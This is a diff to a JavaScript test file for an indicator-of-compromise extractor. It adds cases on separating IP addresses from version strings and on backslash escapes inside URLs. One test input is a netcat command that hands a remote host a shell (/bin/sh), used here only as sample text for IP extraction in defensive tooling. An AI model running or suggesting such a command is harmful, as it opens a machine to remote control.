@@ -385,6 +385,14 @@ test('ioc-extract: a version is not an address; an address next to one is', () =
   ].join('\n'));
   const ips = valuesOfType(r.findings, IOC.IP);
   assert.deepEqual(ips, ['1.1.1.1', '203.0.113.9', '45.33.2.0', '8.8.8.8']);
+  // A flag, or a word that only ends in "version", hides nothing; a `v` on
+  // the number and an identifier ending in Version do.
+  const r2 = extractInterestingStringsCore([
+    "nc -v 45.33.32.156 4444 -e /bin/sh", 'conversion 198.51.100.7', 'subversion: 198.51.100.8',
+    'v1.2.3.4', 'server_version=5.6.7.8', '{"server_version":"5.6.7.9"}', 'FileVersion: "9.8.7.6"', "assemblyVersion='4.3.2.1'",
+    'VERSION 2.2.2.3', 'build 10.0.19041.1', 'dev9.9.9.9',
+  ].join('\n'));
+  assert.deepEqual(valuesOfType(r2.findings, IOC.IP), ['198.51.100.7', '198.51.100.8', '45.33.32.156', '9.9.9.9']);
 });
 
 test('ioc-extract: a string escape on the end of a URL is not part of it', () => {
@@ -393,6 +401,10 @@ test('ioc-extract: a string escape on the end of a URL is not part of it', () =>
   assert.ok(new Set(urls).has('https://login.example.invalid/verify.aspx'), JSON.stringify(urls));
   assert.ok(new Set(urls).has('https://a.example.com/x'));
   assert.ok(!urls.some(u => u.includes('\\')));
+  // An escaped backslash before the letter is not an escape: a JSON
+  // string's `\\n` is a backslash and an `n`.
+  const j = valuesOfType(extractInterestingStringsCore('{"u":"https://a.example.com/b\\\\n"}\n').findings, IOC.URL);
+  assert.ok(!j.includes('https://a.example.com/b'), JSON.stringify(j));
   // Linear: a long run of escapes.
   const t0 = Date.now();
   extractInterestingStringsCore('https://a.example.com/' + '\\n'.repeat(200000) + 'x');
